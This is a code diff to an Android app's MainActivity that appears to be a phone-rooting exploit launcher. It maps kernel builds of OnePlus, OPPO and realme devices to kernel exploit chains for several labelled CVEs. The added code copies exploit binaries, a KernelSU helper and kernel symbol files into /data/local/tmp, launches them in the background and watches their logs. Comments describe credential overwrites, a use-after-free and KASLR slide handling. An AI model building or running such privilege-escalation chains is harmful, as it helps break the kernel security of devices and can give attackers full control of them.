@@ -127,6 +127,7 @@ public class MainActivity extends Activity {
             {"6.1.157-android14-11-o-gdc612721d560", "libtimer98260.so", "timer", ""},
             // OnePlus Ace 5 竞速版 16.0.5.701
             {"6.1.134-android14-11-o-ge00e8c16c614", "libtimer98260.so", "timer", ""},
+            {"6.1.57-android14-11-o-gc85bab029513", "libtimer98260.so", "timer", ""},
             // realme GT5 Pro ColorOS 17.0.0.120 (98260 Timer only)
             {"6.1.157-android14-11-o-gdb34703cc893", "libtimer98260.so", "timer", ""},
             // OnePlus Ace5 Race 17.0.x.101 (6.1.157 ga05da223fb30)
@@ -134,7 +135,7 @@ public class MainActivity extends Activity {
             // vivo Y500 6.1.145 (g02f12e7bde97)
             {"6.1.145-android14-11-g02f12e7bde97", "libtimer98260.so", "timer", ""},
             {"6.1.157-android14-11-o-gb97151f644be", "libtimer98260.so", "timer", ""},
-            // OPPO Find X8s+ PLB110 15.0.1.605 (6.6.66 g4dc61d72e02f)
+            // OPPO Find X8s+ PLB110 15.0.1.605 / OnePlus 13 15.0.0.851 (6.6.66 g4dc61d72e02f)
             {"6.6.66-android15-8-g4dc61d72e02f-abogki415959920-4k", "libtimer98260.so", "timer", ""},
             // 6.6.118 - OnePlus 13 / Ace6 / Find X8 Ultra / Realme GT8 / K13 ...
             {"6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k", "libk66118.so", "run", ""},
@@ -859,6 +860,7 @@ public class MainActivity extends Activity {
         if (m.contains("PJX110")) return "一加 Ace 3 Pro";
         if (m.contains("PLK110")) return "一加 15";
         if (m.contains("PKX110")) return "一加 13T";
+        if (m.contains("PKJ110")) return "OPPO Find X8 Ultra";
         if (m.contains("CPH2649") || m.contains("CPH2653")) return "一加 13";
         return m;
     }
@@ -1404,6 +1406,11 @@ public class MainActivity extends Activity {
             out.add(new Option("cve99491-g5fd", "CVE-2026-99491",
                     "Find X9 Pro 301 / OnePlus Turbo 7 306 g5fd 标定 profile", "uhidroot",
                     "profile_g5fd_stock.json", "", ""));
+            if (Build.DISPLAY.contains("17.0.2.301")) {
+                out.add(new Option("cve143204-op15-171", "CVE-2026-143204 (实验)",
+                        "一加 15 17.0.2.301 · TCP OOO UAF 测试链", "uar",
+                        "uar_op15", "profile_op15_171_cve143204.json", ""));
+            }
         } else if (rel.equals("6.6.89-android15-8-ge6068c2aa11d-abogki454747580-4k")) {
             out.add(new Option("cve99491-k13turbo-501", "CVE-2026-99491",
                     "OPPO K13 Turbo 16.0.3.501 标定 profile", "uhidroot",
@@ -1424,10 +1431,16 @@ public class MainActivity extends Activity {
             out.add(new Option("cve99491-gt8pro-501", "CVE-2026-99491",
                     "realme GT8 Pro 501 / 一加 15 16.0.10.502 标定 profile", "uhidroot",
                     "profile_gt8pro_gb2a876903b49.json", "", ""));
+            out.add(new Option("cve143204-op15-502", "CVE-2026-143204 (实验)",
+                    "一加 15 16.0.10.502 · TCP OOO UAF 测试链", "uar",
+                    "uar_op15", "profile_op15_502_cve143204.json", ""));
         } else if (rel.equals("6.12.23-android16-5-g188c695beb6d-ab14367805-4k")) {
             out.add(new Option("cve99491-op15-701", "CVE-2026-99491",
                     "一加 15 16.0.5.701 标定 profile", "uhidroot",
                     "profile_op15_g188c695beb6d.json", "", ""));
+            out.add(new Option("cve143204-op15-701", "CVE-2026-143204 (实验)",
+                    "一加 15 16.0.5.701 · TCP OOO UAF 测试链", "uar",
+                    "uar_op15", "profile_op15_701_cve143204.json", ""));
         } else if (rel.equals("6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k")) {
             out.add(new Option("cve99491-pad2pro", "CVE-2026-99491",
                     "一加平板2 Pro 16.0.10.600 / OPPO PKB110 标定 profile", "uhidroot",
@@ -1445,11 +1458,11 @@ public class MainActivity extends Activity {
                     "profile_ace6_ge10635625ae9.json", "", ""));
         } else if (rel.equals("6.6.66-android15-8-g4dc61d72e02f-abogki415959920-4k")) {
             out.add(new Option("cve99491-findx8s-605", "CVE-2026-99491",
-                    "OPPO Find X8s+ 15.0.1.605 标定 profile", "uhidroot",
+                    "OPPO Find X8s+ 15.0.1.605 / 一加 13 15.0.0.851 标定 profile", "uhidroot",
                     "profile_plb110_g4dc61d72e02f.json", "", ""));
         } else if (rel.equals("6.6.118-android15-8-g9bc34d5b0c79-abogki537459655-4k")) {
             out.add(new Option("cve99491-13t-ace6", "CVE-2026-99491",
-                    "一加 13T / 一加 Ace6 / OPPO Reno14 Pro 17.0.1.200 标定 profile", "uhidroot",
+                    "一加 13T / 一加 Ace6 / 一加 Turbo 6 / OPPO Reno14 Pro 17.0.1.200 标定 profile", "uhidroot",
                     "profile_op13t_g9bc34d5b0c79.json", "", ""));
         } else if (rel.equals("6.6.118-android15-8-gb1422e39c313-abogki552867473-4k")) {
             out.add(new Option("cve99491-ace6-200", "CVE-2026-99491",
@@ -1457,7 +1470,7 @@ public class MainActivity extends Activity {
                     "profile_op13t_gb1422e39c313.json", "", ""));
         } else if (rel.equals("6.6.118-android15-8-g93e223c276e7-abogki500782043-4k")) {
             out.add(new Option("cve99491-op13-501", "CVE-2026-99491",
-                    "一加 13 / 13T 16.0.9.400~10.500 标定 profile", "uhidroot",
+                    "一加 13 / 13T 16.0.9.400~10.500 / Find X8 Ultra 16.0.9.401 标定 profile", "uhidroot",
                     "profile_op13_g93e223c276e7.json", "", ""));
         } else if (rel.equals("6.6.30-android15-8-g013ec21bba94-abogki383916444-4k")) {
             out.add(new Option("cve99491-gt7pro-510", "CVE-2026-99491",
@@ -1471,6 +1484,10 @@ public class MainActivity extends Activity {
             out.add(new Option("cve99491-ace5-speed", "CVE-2026-99491",
                     "一加 Ace 5 竞速版 16.0.5.701 标定 profile", "uhidroot",
                     "profile_ace5_speed_ge00e8c16c614.json", "", ""));
+        } else if (rel.equals("6.1.57-android14-11-o-gc85bab029513")) {
+            out.add(new Option("cve99491-gt6-110", "CVE-2026-99491",
+                    "真我 GT6 14.1.0.110 标定 profile", "uhidroot",
+                    "profile_gt6_gc85bab029513.json", "", ""));
         } else if (rel.equals("6.1.157-android14-11-o-gdc612721d560")) {
             out.add(new Option("cve99491-ace5-pkg110", "CVE-2026-99491",
                     "一加 Ace 5（PKG110）17.0.1.200 标定 profile", "uhidroot",
@@ -1505,21 +1522,39 @@ public class MainActivity extends Activity {
                     "profile_findn5_gcfe96.json", "", ""));
         } else if (rel.equals("6.18.21-android17-5-o-gc3fe2bc1b709-4k")) {
             out.add(new Option("cve99491-realme-v70", "CVE-2026-99491",
-                    "realme V70 17.0.1.100 标定 profile", "uhidroot",
-                    "profile_realme_v70_gc3fe2bc1b709.json", "", ""));
+                    "realme V70 17.0.1.100 标定 profile", "shark",
+                    "libk99491real.so", "--mode=real_cred", ""));
+            out.add(new Option("cve143204-v70", "CVE-2026-143204 (实验)",
+                    "realme V70 17.0.1.100 · UMH 测试链", "uar61821",
+                    "uar61821", "profile_v70_gc3fe2bc1b709_cve143204.json", ""));
         } else if (rel.equals("6.18.21-android17-5-g7fcbffcad3e1-ab16353812-4k")
-                || rel.equals("6.18.21-android17-5-g5489049a8442-ab16881216-4k")) {
+                || rel.equals("6.18.21-android17-5-g5489049a8442-ab16881216-4k")
+                || rel.equals("6.18.21-android17-5-gf957accaf563-ab15926176-4k")) {
             out.add(new Option("cve99491-61821", "CVE-2026-99491",
                     "6.18 WACOM real_cred 链", "shark",
                     "libk61821r.so", "--mode=real_cred", ""));
+            out.add(new Option("cve143204-pyb110", "CVE-2026-143204 (实验)",
+                    "OnePlus 16 PYB110 · UMH 测试链", "uar61821",
+                    "uar61821",
+                    rel.contains("gf957accaf563")
+                            ? "profile_pyb110_gf957_cve143204.json"
+                            : (rel.contains("g7fcbffcad3e1")
+                               ? "profile_pyb110_g7fcbff_cve143204.json"
+                               : "profile_pyb110_g5489049_cve143204.json"), ""));
         } else if (rel.equals("6.18.21-android17-5-o-g2e4dc058def9-4k")) {
             out.add(new Option("cve99491-a6x-102", "CVE-2026-99491",
                     "OPPO A6x 5G 17.0.0.102 标定 profile（oracle-only 诊断）", "shark",
                     "libk99491real.so", "--mode=real_cred", ""));
+            out.add(new Option("cve143204-a6x", "CVE-2026-143204 (实验)",
+                    "OPPO A6x 5G 17.0.0.102 · UMH 测试链", "uar61821",
+                    "uar61821", "profile_plt140_g2e4dc058def9_cve143204.json", ""));
         } else if (rel.equals("6.18.21-android17-5-o-g22682f37bda8-4k")) {
             out.add(new Option("cve99491-pls120-100", "CVE-2026-99491",
-                    "OPPO PLS120 17.0.0.100 标定 profile", "shark",
+                    "OPPO A6 5G (PLS120) 17.0.0.100 标定 profile", "shark",
                     "libk99491real.so", "--mode=real_cred", ""));
+            out.add(new Option("cve143204-pls120", "CVE-2026-143204 (实验)",
+                    "OPPO A6 5G (PLS120) 17.0.0.100 · UMH 测试链", "uar61821",
+                    "uar61821", "profile_pls120_g22682f37bda8_cve143204.json", ""));
         } else {
             out.add(unavailable99491());
         }
@@ -1527,7 +1562,7 @@ public class MainActivity extends Activity {
         /* ---- CVE-2026-98260 ---- */
         if (rel.equals("6.6.118-android15-8-g9bc34d5b0c79-abogki537459655-4k")
                 || rel.equals("6.6.118-android15-8-gb1422e39c313-abogki552867473-4k")) {
-            out.add(timer("timer98260-13t", "Timer 独立实现 · 一加13T / 一加 Ace6 / OPPO Reno14 Pro 17.0.1.200 profile"));
+            out.add(timer("timer98260-13t", "Timer 独立实现 · 一加13T / 一加 Ace6 / 一加 Turbo 6 / OPPO Reno14 Pro 17.0.1.200 profile"));
             out.add(shark("shark98260-13t", "Shark-en 6.6.118 原生链", row));
         } else if (rel.equals("6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k")) {
             out.add(shark("shark98260-pad2pro", "Shark-en 6.6.118 原生链", row));
@@ -1537,6 +1572,8 @@ public class MainActivity extends Activity {
             out.add(timer("timer98260-ace6ult", "Timer 独立实现 · 一加 Ace6 至尊版 16.0.10.500 profile"));
         } else if (rel.equals("6.1.134-android14-11-o-ge00e8c16c614")) {
             out.add(timer("timer98260-ace5-speed", "Timer 独立实现 · 一加 Ace 5 竞速版 16.0.5.701 profile"));
+        } else if (rel.equals("6.1.57-android14-11-o-gc85bab029513")) {
+            out.add(timer("timer98260-gt6", "Timer 独立实现 · 真我 GT6 14.1.0.110 profile"));
         } else if (rel.equals("6.1.157-android14-11-o-gdc612721d560")) {
             out.add(timer("timer98260-ace5-pkg110", "Timer 独立实现 · 一加 Ace 5（PKG110）17.0.1.200 profile"));
         } else if (rel.equals("5.15.197-android13-8-o-01214-gbee5b6ef6244")) {
@@ -1554,14 +1591,14 @@ public class MainActivity extends Activity {
              * WARN and panics when the vendor kernel has panic_on_warn=1.
              * The 99491 option above is the supported chain. */
         } else if (rel.equals("6.6.66-android15-8-g4dc61d72e02f-abogki415959920-4k")) {
-            out.add(timer("timer98260-findx8s-605", "Timer 独立实现 · OPPO Find X8s+ 15.0.1.605 profile"));
+            out.add(timer("timer98260-findx8s-605", "Timer 独立实现 · OPPO Find X8s+ 15.0.1.605 / 一加 13 15.0.0.851 profile"));
         } else if (rel.equals("6.12.69-android16-6-g242e1a07f878-ab15865446-4k")) {
             out.add(shark("shark98260-g242", "Shark-en 6.12.69 原生链", row));
             out.add(timer("timer98260-g242", "Timer 独立实现 · GT8 Pro profile"));
         } else if (rel.equals("6.6.118-android15-8-ge10635625ae9-abogki577807702-4k")) {
             out.add(timer("timer98260-ace6", "Timer 独立实现 · Ace 6 / GT7 Pro 系列 / Find X8 Ultra 系列 profile"));
         } else if (rel.equals("6.6.118-android15-8-g93e223c276e7-abogki500782043-4k")) {
-            out.add(timer("timer98260-op13-501", "Timer 独立实现 · 一加 13 / 13T 16.0.9.400~10.500 profile"));
+            out.add(timer("timer98260-op13-501", "Timer 独立实现 · 一加 13 / 13T 16.0.9.400~10.500 / Find X8 Ultra 16.0.9.401 profile"));
         } else if (rel.equals("6.6.89-android15-8-ge6068c2aa11d-abogki454747580-4k")) {
             out.add(timer("timer98260-k13turbo-501", "Timer 独立实现 · OPPO K13 Turbo 16.0.3.501 profile"));
         } else if (rel.equals("6.6.89-android15-8-gf4dc45704e54-abogki446052083-4k")) {
@@ -1601,12 +1638,18 @@ public class MainActivity extends Activity {
         } else if (rel.equals("6.18.21-android17-5-o-gc3fe2bc1b709-4k")) {
             out.add(timer("timer98260-realme-v70", "Timer 独立实现 · realme V70 17.0.1.100 profile"));
         } else if (rel.equals("6.18.21-android17-5-g5489049a8442-ab16881216-4k")) {
-            out.add(timer("timer98260-g548", "Timer 独立实现 · OnePlus 16 / Find X10 Pro Max profile"));
+            out.add(timer("timer98260-g548", "Timer 独立实现 · OnePlus 16 / Find X10 Pro Max 17.0.2.301/302 profile"));
+        } else if (rel.equals("6.18.21-android17-5-gf957accaf563-ab15926176-4k")) {
+            out.add(timer("timer98260-gf957", "Timer 独立实现 · OnePlus 16 PYB110 17.0.0.157 profile"));
+            out.add(shark("shark98260-pyb110-gf957", "Shark-en 6.18.21 原生链", row));
+        } else if (rel.equals("6.18.21-android17-5-g7fcbffcad3e1-ab16353812-4k")) {
+            out.add(timer("timer98260-g7fcbff", "Timer 独立实现 · OnePlus 16 PYB110 17.0.1.201 profile"));
+            out.add(shark("shark98260-pyb110-g7fcbff", "Shark-en 6.18.21 原生链", row));
         } else if (rel.equals("6.18.21-android17-5-o-g2e4dc058def9-4k")) {
             /* Timer is hidden for A6x: its first fake_cred plant hits a WARN
              * and reboots on this vendor kernel. Only 99491 is offered. */
         } else if (rel.equals("6.18.21-android17-5-o-g22682f37bda8-4k")) {
-            out.add(timer("timer98260-pls120-100", "Timer 独立实现 · OPPO PLS120 17.0.0.100 profile"));
+            out.add(timer("timer98260-pls120-100", "Timer 独立实现 · OPPO A6 5G (PLS120) 17.0.0.100 profile"));
         } else if (rel.equals("6.12.23-android16-5-gb2a876903b49-ab14541642-4k")) {
             out.add(timer("timer98260-gt8pro-501", "Timer 独立实现 · realme GT8 Pro 501 / 一加 15 16.0.10.502 profile"));
         } else if (rel.equals("6.12.23-android16-5-g188c695beb6d-ab14367805-4k")) {
@@ -1786,6 +1829,105 @@ public class MainActivity extends Activity {
                 last = tail;
             if (tail.contains("TOOL_RC="))
                 break;
+        }
+        return last;
+    }
+
+    private String runUar(String[] baseEnv, String profileAsset) throws Exception {
+        String nativeDir = getApplicationInfo().nativeLibraryDir;
+        File dir = new File(getExternalFilesDir(null), "cve143204");
+        if (!dir.exists() && !dir.mkdirs()) throw new Exception("mkdir " + dir);
+        File exe = copyAsset("uar_op15", new File(dir, "uar"));
+        File prof = copyAsset(profileAsset, new File(dir, "profile.json"));
+        String work = "/data/local/tmp/cve143204";
+        String logPath = "/data/local/tmp/cve143204.log";
+        java.util.List<String> preps = new java.util.ArrayList<String>();
+        preps.add("mkdir -p " + work);
+        preps.add("cp '" + exe.getAbsolutePath() + "' " + work + "/uar");
+        preps.add("cp '" + prof.getAbsolutePath() + "' " + work + "/profile.json");
+        preps.add("chmod 755 " + work + "/uar");
+        /* 143204 late-load needs /data/local/tmp/ksyms_raw.txt (link-time
+         * symbols, one "addr name" per line; the exploit adds the KASLR
+         * slide).  Only the 17.0.2.301 build ships one so far. */
+        if ("profile_op15_171_cve143204.json".equals(profileAsset)) {
+            File ksyms = copyAsset("ksyms_raw_op15_171.txt",
+                    new File(dir, "ksyms_raw.txt"));
+            preps.add("cp '" + ksyms.getAbsolutePath()
+                    + "' /data/local/tmp/ksyms_raw.txt");
+            preps.add("chmod 644 /data/local/tmp/ksyms_raw.txt");
+        }
+        for (String pc : preps) {
+            String out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc}, baseEnv, "/");
+            if (out.contains("__ERR__") || !out.contains("__EXIT__0"))
+                throw new Exception("143204 部署失败: " + out.trim());
+        }
+        String env = "UAR_MANAGER='" + managerPkg + "' CVE143204_PROFILE='" + work + "/profile.json'";
+        String bg = "( " + env + " setsid '" + work + "/uar' --profile '" + work + "/profile.json'"
+                + " </dev/null > " + logPath + " 2>&1;"
+                + " echo UAR_RC=$? >> " + logPath + " ) & sleep 1; echo UAR_STARTED";
+        String launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bg}, baseEnv, "/");
+        append("[*] 启动 143204: " + launch.trim());
+        if (!launch.contains("UAR_STARTED"))
+            throw new Exception("143204 启动失败: " + launch.trim());
+        String last = "";
+        for (int i = 0; i < 180; i++) {
+            Thread.sleep(2000);
+            String tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 240 " + logPath + " 2>/dev/null"}, baseEnv, "/");
+            if (!tail.contains("__ERR__") && !tail.trim().isEmpty()) last = tail;
+            if (tail.contains("UAR_RC=") || tail.contains("GATE_FAIL")
+                    || tail.contains("LEAK_FAIL")
+                    || tail.contains("LATE_LOAD_END")) break;
+        }
+        return last;
+    }
+
+    /** CVE-2026-143204, 6.18.21 UMH chain (profile driven). */
+    private String runUar61821(String[] baseEnv, String profileAsset) throws Exception {
+        File dir = new File(getExternalFilesDir(null), "cve143204_61821");
+        if (!dir.exists() && !dir.mkdirs()) throw new Exception("mkdir " + dir);
+        File exe = copyAsset("uar61821", new File(dir, "uar61821"));
+        File helper = copyAsset("umh_ksu_helper", new File(dir, "umh_ksu_helper"));
+        File prof = copyAsset(profileAsset, new File(dir, "profile.json"));
+        String work = "/data/local/tmp/cve143204_61821";
+        String logPath = "/data/local/tmp/cve143204_61821.log";
+        String[] preps = {
+                "mkdir -p " + work,
+                "cp '" + exe.getAbsolutePath() + "' " + work + "/uar61821",
+                "cp '" + helper.getAbsolutePath() + "' " + work + "/umh_ksu_helper",
+                "cp '" + prof.getAbsolutePath() + "' " + work + "/profile.json",
+                "chmod 755 " + work + "/uar61821 " + work + "/umh_ksu_helper"
+        };
+        for (String pc : preps) {
+            String out = Shz.exec(new String[]{"/system/bin/sh", "-c", pc}, baseEnv, "/");
+            if (out.contains("__ERR__") || !out.contains("__EXIT__0"))
+                throw new Exception("143204-61821 部署失败: " + out.trim());
+        }
+        String env = "UAR_MANAGER='" + managerPkg + "' UAR_KSU_PKG='" + managerPkg + "'"
+                + " GATE_ATTEMPTS=8"
+                + " CVE143204_PROFILE='" + work + "/profile.json'";
+        String bg = "( " + env + " setsid '" + work + "/uar61821'"
+                + " --profile '" + work + "/profile.json'"
+                + " --helper '" + work + "/umh_ksu_helper'"
+                + " --marker '" + work + "/ksu_marker.txt'"
+                + " </dev/null > " + logPath + " 2>&1;"
+                + " echo UAR_RC=$? >> " + logPath + " ) & sleep 1; echo UAR_STARTED";
+        String launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bg}, baseEnv, "/");
+        append("[*] 启动 143204-61821: " + launch.trim());
+        if (!launch.contains("UAR_STARTED"))
+            throw new Exception("143204-61821 启动失败: " + launch.trim());
+        String last = "";
+        for (int i = 0; i < 420; i++) {
+            Thread.sleep(2000);
+            String tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 240 " + logPath + " 2>/dev/null"}, baseEnv, "/");
+            if (!tail.contains("__ERR__") && !tail.trim().isEmpty()) last = tail;
+            if (tail.contains("UAR_RC=") || tail.contains("PAUSE_RETAIN")
+                    || tail.contains("KEEPER_UNAVAILABLE")
+                    || tail.contains("PROFILE_LOAD_FAILED")
+                    || tail.contains("PROFILE_RUNTIME_FAILED")
+                    || tail.contains("UMH_HELPER_DONE")
+                    || tail.contains("UAR_DONE_EXIT")) break;
         }
         return last;
     }
@@ -2803,7 +2945,10 @@ public class MainActivity extends Activity {
                         "/data/local/tmp/shark_ic.log",
                         "/data/local/tmp/shark_last.log",
                         "/data/local/tmp/ghostlock49.log",
-                        "/data/local/tmp/ghostlock49_ksu.log"
+                        "/data/local/tmp/ghostlock49_ksu.log",
+                        "/data/local/tmp/cve143204.log",
+                        "/data/local/tmp/cve99491_run.log",
+                        "/data/local/tmp/cve143204_61821.log",
                 };
                 for (String f : files) {
                     sb.append("===== ").append(f).append(" =====\n");
@@ -2983,6 +3128,18 @@ public class MainActivity extends Activity {
                         append("[*] 开始执行 GhostLock 4.9 引擎，最长等待 360 秒…");
                         chainOut = runGhostlock(baseEnv);
                         append(chainOut);
+                    } else if ("uar".equals(opt.kind)) {
+                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 内核: " + release);
+                        append("[*] 开始执行 CVE-2026-143204 实验链，最长等待 360 秒…");
+                        chainOut = runUar(baseEnv, opt.arg);
+                        append(chainOut);
+                    } else if ("uar61821".equals(opt.kind)) {
+                        append("[*] 漏洞: " + opt.title + " · " + opt.desc);
+                        append("[*] 内核: " + release);
+                        append("[*] 开始执行 CVE-2026-143204 (6.18 UMH) 实验链，最长等待 360 秒…");
+                        chainOut = runUar61821(baseEnv, opt.arg);
+                        append(chainOut);
                     } else {
                         List<String> env = new ArrayList<String>();
                         env.add("PATH=/system/bin:/system/xbin:/data/adb/ksu/bin");
@@ -3006,14 +3163,25 @@ public class MainActivity extends Activity {
                         if ("yes".equals(opt.payload)) {
                             env.add("PAYLOAD_CMD=sh /data/local/tmp/ksu_stage.sh " + managerPkg);
                         }
+                        boolean gf957 = release.contains("gf957accaf563")
+                                && opt.id.equals("cve99491-61821");
                         if (opt.id.equals("cve99491-a6x-102")
-                                || opt.id.equals("cve99491-pls120-100")) {
+                                || opt.id.equals("cve99491-pls120-100")
+                                || opt.id.equals("cve99491-realme-v70")
+                                || gf957) {
                             try {
                                 boolean isA6x = opt.id.equals("cve99491-a6x-102");
                                 String asset = isA6x
                                         ? "profile_a6x_g2e4dc_99491.json"
-                                        : "profile_pls120_g22682f37bda8.json";
-                                String tag = isA6x ? "A6x" : "PLS120";
+                                        : (opt.id.equals("cve99491-realme-v70")
+                                           ? "profile_realme_v70_gc3fe2bc1b709.json"
+                                           : (gf957
+                                              ? "profile_pyb110_gf957_cve99491.json"
+                                              : "profile_pls120_g22682f37bda8.json"));
+                                String tag = isA6x ? "A6x"
+                                        : (opt.id.equals("cve99491-realme-v70")
+                                           ? "realme V70"
+                                           : (gf957 ? "OnePlus 16 gf957" : "OPPO A6 5G (PLS120)"));
                                 File prof = new File(getExternalFilesDir(null), asset);
                                 copyAsset(asset, prof);
                                 Shz.exec(new String[]{"/system/bin/sh", "-c",
